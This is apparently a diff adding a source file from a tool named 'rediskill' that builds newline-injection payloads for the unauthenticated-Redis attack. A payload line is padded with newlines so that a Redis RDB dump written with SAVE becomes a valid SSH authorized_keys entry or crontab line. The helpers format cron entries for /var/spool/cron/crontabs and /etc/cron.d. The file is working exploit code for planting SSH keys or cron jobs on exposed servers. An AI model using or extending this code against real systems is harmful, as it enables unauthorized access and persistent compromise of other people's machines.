@@ -1,0 +1,56 @@
+namespace rediskill;
+
+/// Newline-injection wrapper around one payload line.
+///
+/// The Redis RDB written by `SAVE` is:
+///   "REDIS0011" + aux fields + 0xFE 0x00 + 0xFB ... + 0x00 + key + value-len + <VALUE> + 0xFF + crc64
+/// With `<VALUE>` = "\n\n" + line + "\n\n":
+///   * everything before the first LF (RDB header, aux fields, key name, value length) is one
+///     junk line ignored by sshd (invalid authorized_keys line) and cron (unparseable entry);
+///   * `line` sits alone on its own LF-terminated line;
+///   * the trailing 0xFF + 8-byte CRC64 lands after the final "\n\n" on a separate junk line.
+pub fn rdb_line_payload(line: str) -> Vec<u8> {
+    let clean = line.trim()
+    let b = std.bytes.Bytes.with_capacity(clean.len() + 4u64)
+    b.push_str("\n\n")
+    b.push_str(clean)
+    b.push_str("\n\n")
+    b.into_vec()
+}
+
+/// Payload bytes for an OpenSSH `authorized_keys` file: "\n\n<ssh pubkey line>\n\n".
+pub fn rdb_ssh_payload(pubkey_line: str) -> Vec<u8> {
+    rdb_line_payload(pubkey_line)
+}
+
+/// Payload bytes for a crontab / cron.d file: "\n\n<cron line>\n\n".
+pub fn rdb_cron_payload(cron_line: str) -> Vec<u8> {
+    rdb_line_payload(cron_line)
+}
+
+/// Returns the trimmed line when it is non-empty and contains no CR, LF or NUL; `None` otherwise.
+pub fn clean_payload_line(line: str) -> Option<str> {
+    let t = line.trim()
+    if t.len() == 0u64 {
+        return .None
+    }
+    for i in 0..t.len() {
+        let c = t.byte(i)
+        if c == 10u8 || c == 13u8 || c == 0u8 {
+            return .None
+        }
+    }
+    .Some(t.clone())
+}
+
+/// Legacy crontab line for a vixie-cron user spool file (`/var/spool/cron/crontabs/<user>`):
+/// five schedule fields then the command (no user field).
+pub fn cron_spool_line(schedule: str, command: str) -> str {
+    "${schedule.trim()} ${command.trim()}"
+}
+
+/// Line for a system crontab (`/etc/crontab`) or a `/etc/cron.d/<name>` drop-in:
+/// five schedule fields, the user, then the command.
+pub fn cron_system_line(schedule: str, user: str, command: str) -> str {
+    "${schedule.trim()} ${user.trim()} ${command.trim()}"
+}
